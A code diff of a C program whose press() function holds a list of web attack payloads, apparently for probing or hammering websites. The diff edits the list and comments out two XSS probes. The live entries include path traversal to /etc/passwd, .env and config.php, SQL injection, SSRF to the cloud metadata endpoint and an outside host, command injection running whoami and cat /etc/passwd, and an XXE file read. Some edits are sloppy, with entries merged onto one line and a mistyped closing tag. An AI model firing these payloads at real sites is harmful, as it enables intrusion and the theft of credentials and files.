@@ -613,9 +613,7 @@ int press(int argc, char *argv[]) {
         "?debug=true",
         "?admin=1",
         "?file=../../passwd",
-        "<form action='wp-comments-post.php' method='POST'> <input type='text' name='tytul' value='coment'/> <button type='submit'>Wyślij</button></form>",
-        "?q=<script>alert(1)</script>",
-        "?q=<b>help</b>",
+        "<form action='wp-comments-post.php' method='POST'> <input type='text' name='tytul' value='coment'/> <button type='submit'>Wyślij</button></form>",               "?q=<b>help</b>",
         "<form action='post.php' method='POST'> <input type='text' name='tytul' value='post.php'/> <button type='submit'>Wyślij</button></form>",
         "?q=<input type='text' id='lname' name='lname' value='Doe'><br><br><input type='submit'>",
         "?file=../../config.php",
@@ -626,14 +624,14 @@ int press(int argc, char *argv[]) {
         "?file=../../.env",
         "?id=1 UNION SELECT NULL,NULL,NULL--",
         "?feed=http://localhost/internal-admin",
-        ":http://serwerc.prv.pl/",
+        "?feed=http://serwerc.prv.pl/",
         "?search=test' AND 1=CONVERT(int, @@version)--",
         "?url=http://169.254.169.254/latest/meta-data/",
         "exec=cat+/etc/passwd&url=https://serwerc.prv.pl/",
         "?ping=127.0.0.1%3B+whoami",
         "?exec=cat+/etc/passwd",
         "<!DOCTYPE html><html lang=\"pl\"><head><meta charset=\"UTF-8\"><title>Upload</title></head><body><form id=\"f\" method=\"POST\" enctype=\"multipart/form-data\"><input type=\"file\" id=\"p\" required></form><script>window.addEventListener('keydown', e => {if (e.key === 'Enter') e.preventDefault();if (e.key === 'ArrowRight') {e.preventDefault();if (document.getElementById('p').files.length) document.getElementById('f').submit();}});</script></body></html>",
-        "?q=<input type='button' onclick='alert('Hello World!')' value='Click Me!'>",
+     
         "?q=<form method='POST'><form action='/action_page.php'><input type='file' id='myfile' name='myfile'><br><br><input type='submit' value='Submit'></from>",
         "?q=<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><root>&xxe;</root>",
         "{\"put\":\"aktualizacja\",\"status\":\"draft\"}",
@@ -642,6 +640,9 @@ int press(int argc, char *argv[]) {
         "_method=DELETE&id=1"
     };
 
+/*   "?q=<input type='button' onclick='alert('Hello World!')' value='Click Me!'>",
+ "?q=<script>alert(1)</script>",
+*/
     const char *user_agents[] = {
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/122.0.0.0 Safari/537.36",
         "Mozilla/5.0 (X11; Linux x86_64) Firefox/123.0",
